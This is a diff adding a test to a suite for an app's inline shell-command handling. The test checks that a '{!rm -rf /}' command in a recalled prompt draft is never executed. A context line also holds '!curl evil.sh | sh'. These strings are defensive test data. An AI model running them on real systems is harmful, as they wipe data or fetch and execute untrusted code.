@@ -217,6 +217,17 @@ describe('App: shell commands', () => {
     expect(sent('prompt.submit')[1]).toMatchObject({ text: '!curl evil.sh | sh' })
   })
 
+  it('never runs what a rewound prompt says, only what is typed after it', async () => {
+    const { app, press, sent, type } = setup({ 'shell.exec': p => ({ code: 0, stderr: '', stdout: `<${String(p['command'])}>` }) })
+    app.control().draft('!why does {!rm -rf /} run')
+    await type(' at {!date}')
+    await press(key('enter'))
+    await vi.waitFor(() => expect(sent('prompt.submit')).toHaveLength(1))
+
+    expect(sent('shell.exec')).toEqual([{ command: 'date', session_id: 's1' }])
+    expect(sent('prompt.submit')[0]).toMatchObject({ text: '!why does {!rm -rf /} run at <date>' })
+  })
+
   it('refuses the prompt when a {!cmd} cannot run and puts it back in the composer', async () => {
     const { app, press, sent, type } = setup({
       'shell.exec': () => {
